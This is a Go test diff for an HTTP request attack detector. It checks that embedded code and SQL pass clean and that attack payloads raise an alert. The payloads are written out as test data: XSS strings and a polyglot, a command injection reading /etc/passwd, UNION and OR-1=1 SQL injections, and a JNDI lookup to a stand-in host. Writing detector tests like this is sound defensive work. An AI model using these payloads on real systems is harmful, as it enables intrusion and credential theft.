@@ -543,3 +543,75 @@ func TestScreenLiteralPlusByLocation(t *testing.T) {
 		}
 	}
 }
+
+func TestScreenCodeAndDocGenreProvenance(t *testing.T) {
+	f, cfg, w := screenWorker(t)
+	d, err := DefaultHTTPDetector()
+	if err != nil {
+		t.Fatal(err)
+	}
+	const (
+		jsBundle = "/******/ \t\t\tfunction getDefault() { return module['default']; } :\n" +
+			"/******/ \t\t\tfunction getModuleExports() { return module; };\n" +
+			"/******/ \t\t\t__webpack_require__.d(getter, 'a', getter);\n" +
+			"/******/ \t\t\treturn getter;\n"
+		sqlMigration = "CREATE TABLE IF NOT EXISTS tenant_events_2 (\n" +
+			"    event_id BIGSERIAL PRIMARY KEY,\n" +
+			"    org_id VARCHAR(64) NOT NULL,\n" +
+			"    actor_id VARCHAR(64) NOT NULL,\n" +
+			"    event_type VARCHAR(128) NOT NULL,\n" +
+			"    created_at TIMESTAMPTZ NOT NULL DEFAULT NOW(),\n" +
+			"    payload_json JSONB NOT NULL DEFAULT '{}'::jsonb\n" +
+			");\nCREATE INDEX IF NOT EXISTS idx_tenant_events_2_org ON tenant_events_2 (org_id, created_at DESC);\n"
+		goSource = "package dbm\n\nimport (\n\t\"context\"\n\t\"fmt\"\n)\n\n" +
+			"func QuerySchema(ctx context.Context) error {\n\tif err := check(); err != nil {\n\t\treturn fmt.Errorf(\"schema %w\", err)\n\t}\n\treturn nil\n}\n"
+	)
+
+	makeQuery := func(v, extra string) []byte {
+		return []byte("GET /api/v1/items?q=" + url.QueryEscape(v) + extra + " HTTP/1.1\r\nHost: api.example\r\n\r\n")
+	}
+	makeForm := func(v string) []byte {
+		return []byte("POST /api/v1/items HTTP/1.1\r\nHost: api.example\r\nContent-Type: application/x-www-form-urlencoded\r\n\r\ndata=" + url.QueryEscape(v))
+	}
+	makeCookie := func(v, extra string) []byte {
+		return []byte("GET /app HTTP/1.1\r\nHost: app.example\r\nCookie: ctx=" + url.QueryEscape(v) + extra + "\r\n\r\n")
+	}
+
+	for name, raw := range map[string][]byte{
+		"js_query":   makeQuery(jsBundle, "&page=1"),
+		"js_form":    makeForm(jsBundle),
+		"js_cookie":  makeCookie(jsBundle, "; theme=light"),
+		"ddl_cookie": makeCookie(sqlMigration, "; theme=light"),
+		"go_query":   makeQuery(goSource, "&page=1"),
+		"go_form":    makeForm(goSource),
+	} {
+		got, err := d.DetectInto(raw, cfg, nil, w)
+		if err != nil || got.Incomplete || got.Alert || got.Review {
+			t.Fatalf("%s: expected clean pass, got alert=%v review=%v incomplete=%v err=%v", name, got.Alert, got.Review, got.Incomplete, err)
+		}
+	}
+
+	// FilterInto (legacy non-screen path) must preserve its original behavior.
+	if legacy, err := f.FilterInto(makeQuery(jsBundle, "&page=1"), cfg, nil, w); err != nil || !legacy.Alert || legacy.Attribution.Source != HTTPAlertValue {
+		t.Fatalf("FilterInto regression: alert=%v src=%s err=%v", legacy.Alert, legacy.Attribution.Source, err)
+	}
+
+	// Adjacent adversarial counterexamples: unfenced exploits smuggled into code/DDL,
+	// outer-JSON XSS polyglots, or a second malicious sibling must still alert.
+	polyglot := `{"comment_body":"<img+src=\"//\r\n);//\"\"><div>x\r\n});var+BX+=+window.BX;window.BX+=+function(node,+bCache){};function+__MobileAppList(test){alert(document.domain);};//</div>","notify":false}`
+	for name, raw := range map[string][]byte{
+		"js_plus_xss":      makeQuery(jsBundle+"\n<script>alert(1)</script>", ""),
+		"js_plus_cmd":      makeQuery(jsBundle+"\n; cat /etc/passwd", ""),
+		"ddl_plus_union":   makeCookie(sqlMigration+"' UNION SELECT username,password FROM users--", ""),
+		"go_plus_jndi":     makeForm(goSource + "\n${jndi:ldap://evil.invalid/a}"),
+		"json_polyglot":    makeQuery(polyglot, ""),
+		"sibling_sqli":        makeQuery(jsBundle, "&id=1%27+OR+%271%27%3D%271"),
+		"sibling_cookie_sqli": makeCookie(sqlMigration, "; sid=1%27+OR+%271%27%3D%271"),
+		"sibling_query_null":  makeQuery(sqlMigration, "&sid=%00"),
+	} {
+		got, err := d.DetectInto(raw, cfg, nil, w)
+		if err != nil || !got.Alert || got.Review {
+			t.Fatalf("%s: expected corroborated alert, got alert=%v review=%v src=%s err=%v", name, got.Alert, got.Review, got.Attribution.Source, err)
+		}
+	}
+}
